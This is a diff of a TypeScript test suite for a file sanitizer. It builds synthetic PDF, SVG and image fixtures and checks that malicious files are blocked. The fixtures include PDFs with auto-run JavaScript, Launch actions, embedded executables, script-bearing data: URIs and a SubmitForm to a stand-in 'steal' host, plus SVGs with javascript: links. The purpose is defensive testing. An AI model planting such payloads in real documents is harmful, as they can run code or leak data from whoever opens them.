@@ -3,6 +3,37 @@ import { sanitizePdf, sanitizeSvg, sanitizeFile } from "./file-sanitizer";
 import fs from "fs";
 import path from "path";
 
+// Complete, metadata-free, white 1×1 fixtures generated from raw pixels with sharp.
+const png = Buffer.from(
+  "iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAIAAACQd1PeAAAACXBIWXMAAAPoAAAD6AG1e1JrAAAADElEQVQImWP4//8/AAX+Av5Y8msOAAAAAElFTkSuQmCC",
+  "base64"
+);
+const jpeg = Buffer.from(
+  "/9j/2wBDAAYEBQYFBAYGBQYHBwYIChAKCgkJChQODwwQFxQYGBcUFhYaHSUfGhsjHBYWICwgIyYnKSopGR8tMC0oMCUoKSj/2wBDAQcHBwoIChMKChMoGhYaKCgoKCgoKCgoKCgoKCgoKCgoKCgoKCgoKCgoKCgoKCgoKCgoKCgoKCgoKCgoKCgoKCj/wAARCAABAAEDASIAAhEBAxEB/8QAFQABAQAAAAAAAAAAAAAAAAAAAAj/xAAUEAEAAAAAAAAAAAAAAAAAAAAA/8QAFAEBAAAAAAAAAAAAAAAAAAAAAP/EABQRAQAAAAAAAAAAAAAAAAAAAAD/2gAMAwEAAhEDEQA/AKpAB//Z",
+  "base64"
+);
+function syntheticPdf(catalogEntries = "") {
+  const stream = "BT /F1 12 Tf 72 720 Td (Synthetic fixture) Tj ET\n";
+  const objects = [
+    `<< /Type /Catalog /Pages 2 0 R ${catalogEntries} >>`,
+    "<< /Type /Pages /Kids [3 0 R] /Count 1 >>",
+    "<< /Type /Page /Parent 2 0 R /MediaBox [0 0 612 792] /Resources << /Font << /F1 5 0 R >> >> /Contents 4 0 R >>",
+    `<< /Length ${Buffer.byteLength(stream)} >>\nstream\n${stream}endstream`,
+    "<< /Type /Font /Subtype /Type1 /BaseFont /Helvetica >>",
+  ];
+  let content = "%PDF-1.4\n";
+  const offsets = objects.map((object, index) => {
+    const offset = Buffer.byteLength(content);
+    content += `${index + 1} 0 obj\n${object}\nendobj\n`;
+    return offset;
+  });
+  const xref = Buffer.byteLength(content);
+  content += `xref\n0 ${objects.length + 1}\n0000000000 65535 f \n`;
+  content += offsets.map(offset => `${String(offset).padStart(10, "0")} 00000 n \n`).join("");
+  content += `trailer\n<< /Size ${objects.length + 1} /Root 1 0 R >>\nstartxref\n${xref}\n%%EOF\n`;
+  return Buffer.from(content);
+}
+
 // ═══════════════════════════════════════════════════════════════════════════════
 // FILE SANITIZER TESTS — Malicious file detection
 // ═══════════════════════════════════════════════════════════════════════════════
@@ -11,8 +42,7 @@ describe("File Sanitizer", () => {
 
   describe("PDF Sanitization", () => {
     it("allows a normal PDF without threats", () => {
-      // Minimal valid PDF structure
-      const normalPdf = Buffer.from("%PDF-1.4\n1 0 obj\n<< /Type /Catalog >>\nendobj\n%%EOF");
+      const normalPdf = syntheticPdf();
       const result = sanitizePdf(normalPdf);
       expect(result.safe).toBe(true);
       expect(result.threats).toHaveLength(0);
@@ -20,7 +50,7 @@ describe("File Sanitizer", () => {
     });
 
     it("blocks PDF with JavaScript", () => {
-      const maliciousPdf = Buffer.from("%PDF-1.4\n/JavaScript /JS (app.alert('XSS'))\n%%EOF");
+      const maliciousPdf = syntheticPdf("/OpenAction << /S /JavaScript /JS (app.alert('XSS')) >>");
       const result = sanitizePdf(maliciousPdf);
       expect(result.safe).toBe(false);
       expect(result.threats.length).toBeGreaterThan(0);
@@ -28,28 +58,28 @@ describe("File Sanitizer", () => {
     });
 
     it("blocks PDF with Launch action", () => {
-      const maliciousPdf = Buffer.from("%PDF-1.4\n/Launch /Action /F (cmd.exe)\n%%EOF");
+      const maliciousPdf = syntheticPdf("/OpenAction << /S /Launch /F (synthetic.exe) >>");
       const result = sanitizePdf(maliciousPdf);
       expect(result.safe).toBe(false);
       expect(result.threats[0]).toMatch(/Launch/i);
     });
 
     it("blocks PDF with embedded executable", () => {
-      const maliciousPdf = Buffer.from("%PDF-1.4\n/EmbeddedFile payload.exe\n%%EOF");
+      const maliciousPdf = syntheticPdf("/Fixture << /Type /EmbeddedFile /F (payload.exe) >>");
       const result = sanitizePdf(maliciousPdf);
       expect(result.safe).toBe(false);
       expect(result.threats[0]).toMatch(/executável/i);
     });
 
     it("blocks PDF with data: URI", () => {
-      const maliciousPdf = Buffer.from("%PDF-1.4\n/URI (data:text/html,<script>alert(1)</script>)\n%%EOF");
+      const maliciousPdf = syntheticPdf("/OpenAction << /S /URI /URI (data:text/html,<script>alert(1)</script>) >>");
       const result = sanitizePdf(maliciousPdf);
       expect(result.safe).toBe(false);
       expect(result.threats[0]).toMatch(/URI|protocolo/i);
     });
 
     it("blocks PDF with SubmitForm action", () => {
-      const maliciousPdf = Buffer.from("%PDF-1.4\n/SubmitForm /URL (https://evil.com/steal)\n%%EOF");
+      const maliciousPdf = syntheticPdf("/OpenAction << /S /SubmitForm /F (https://example.invalid/steal) >>");
       const result = sanitizePdf(maliciousPdf);
       expect(result.safe).toBe(false);
       expect(result.threats[0]).toMatch(/formulário|submissão/i);
@@ -84,19 +114,46 @@ describe("File Sanitizer", () => {
       expect(result.safe).toBe(false);
       expect(result.threats.some(t => t.match(/foreignObject/i))).toBe(true);
     });
+
+    it.each([
+      '<image href="https://example.invalid/image.png"/>',
+      '<image xlink:href="//example.invalid/image.png"/>',
+      '<image href="data:image/png;base64,AA=="/>',
+      '<a href="javascript:alert(1)"><rect width="1" height="1"/></a>',
+      '<style>@import "https://example.invalid/style.css";</style>',
+      '<rect style="fill:url(https://example.invalid/image.svg)"/>',
+    ])("blocks external or active SVG references: %s", reference => {
+      const result = sanitizeSvg(Buffer.from(
+        `<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink">${reference}</svg>`
+      ));
+      expect(result.safe).toBe(false);
+      expect(result.threats).toContain("SVG contém referência externa ou activa não permitida.");
+    });
   });
 
   describe("General sanitizeFile", () => {
-    it("allows JPEG images without scanning", async () => {
-      const jpegBuffer = Buffer.from([0xFF, 0xD8, 0xFF, 0xE0]); // JPEG magic bytes
-      const result = await sanitizeFile(jpegBuffer, "image/jpeg", "photo.jpg");
-      expect(result.safe).toBe(true);
+    it("allows a complete JPEG after bounded decoding", async () => {
+      const result = await sanitizeFile(jpeg, "image/jpeg", "photo.jpg");
+      expect(result).toEqual({ safe: true, threats: [], fileType: "image/jpeg" });
     });
 
-    it("allows PNG images without scanning", async () => {
-      const pngBuffer = Buffer.from([0x89, 0x50, 0x4E, 0x47]); // PNG magic bytes
-      const result = await sanitizeFile(pngBuffer, "image/png", "photo.png");
-      expect(result.safe).toBe(true);
+    it("allows a complete PNG after bounded decoding", async () => {
+      const result = await sanitizeFile(png, "image/png", "photo.png");
+      expect(result).toEqual({ safe: true, threats: [], fileType: "image/png" });
+    });
+
+    it.each([
+      [Buffer.from([0xFF, 0xD8, 0xFF, 0xE0]), "image/jpeg", "photo.jpg"],
+      [png.subarray(0, 4), "image/png", "photo.png"],
+      [png.subarray(0, 8), "image/png", "photo.png"],
+      [png.subarray(0, 33), "image/png", "photo.png"],
+      [png, "image/jpeg", "photo.jpg"],
+      [jpeg, "image/png", "photo.png"],
+      [png, "image/png", "photo.jpg"],
+    ] as const)("rejects truncated images or incoherent MIME/extension (%s, %s, %s)", async (bytes, mime, filename) => {
+      const result = await sanitizeFile(bytes, mime, filename);
+      expect(result.safe).toBe(false);
+      expect(result.threats.length).toBeGreaterThan(0);
     });
 
     it("allows CSV files without scanning", async () => {
@@ -106,7 +163,7 @@ describe("File Sanitizer", () => {
     });
 
     it("scans PDFs for threats", async () => {
-      const maliciousPdf = Buffer.from("%PDF-1.4\n/JavaScript /JS (evil)\n%%EOF");
+      const maliciousPdf = syntheticPdf("/OpenAction << /S /JavaScript /JS (synthetic) >>");
       const result = await sanitizeFile(maliciousPdf, "application/pdf", "report.pdf");
       expect(result.safe).toBe(false);
     });
